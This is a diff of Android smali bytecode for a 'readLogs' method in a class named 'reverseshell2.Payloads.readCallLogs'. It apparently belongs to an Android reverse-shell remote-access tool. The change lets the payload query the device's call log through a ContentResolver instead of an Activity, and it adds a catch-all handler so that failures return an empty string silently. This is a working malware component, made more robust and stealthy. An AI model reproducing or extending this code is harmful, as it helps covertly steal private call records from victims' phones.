@@ -35,6 +35,7 @@
 .method public readLogs()Ljava/lang/String;
     .locals 14
 
+    :try_start_all
     .line 25
     const-string v0, "content://call_log/calls"
 
@@ -44,7 +45,11 @@
 
     .line 26
     .local v0, "allCalls":Landroid/net/Uri;
-    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/readCallLogs;->activity:Landroid/app/Activity;
+    iget-object v1, p0, Lcom/example/reverseshell2/Payloads/readCallLogs;->context:Landroid/content/Context;
+
+    invoke-virtual {v1}, Landroid/content/Context;->getContentResolver()Landroid/content/ContentResolver;
+
+    move-result-object v1
 
     const/4 v3, 0x0
 
@@ -56,7 +61,7 @@
 
     move-object v2, v0
 
-    invoke-virtual/range {v1 .. v6}, Landroid/app/Activity;->managedQuery(Landroid/net/Uri;[Ljava/lang/String;Ljava/lang/String;[Ljava/lang/String;Ljava/lang/String;)Landroid/database/Cursor;
+    invoke-virtual/range {v1 .. v6}, Landroid/content/ContentResolver;->query(Landroid/net/Uri;[Ljava/lang/String;Ljava/lang/String;[Ljava/lang/String;Ljava/lang/String;)Landroid/database/Cursor;
 
     move-result-object v1
 
@@ -295,4 +300,14 @@
     iget-object v2, p0, Lcom/example/reverseshell2/Payloads/readCallLogs;->call_logs:Ljava/lang/String;
 
     return-object v2
+
+    :try_end_all
+    .catch Ljava/lang/Exception; {:try_start_all .. :try_end_all} :catch_all
+
+    :catch_all
+    move-exception v0
+
+    const-string v0, ""
+
+    return-object v0
 .end method
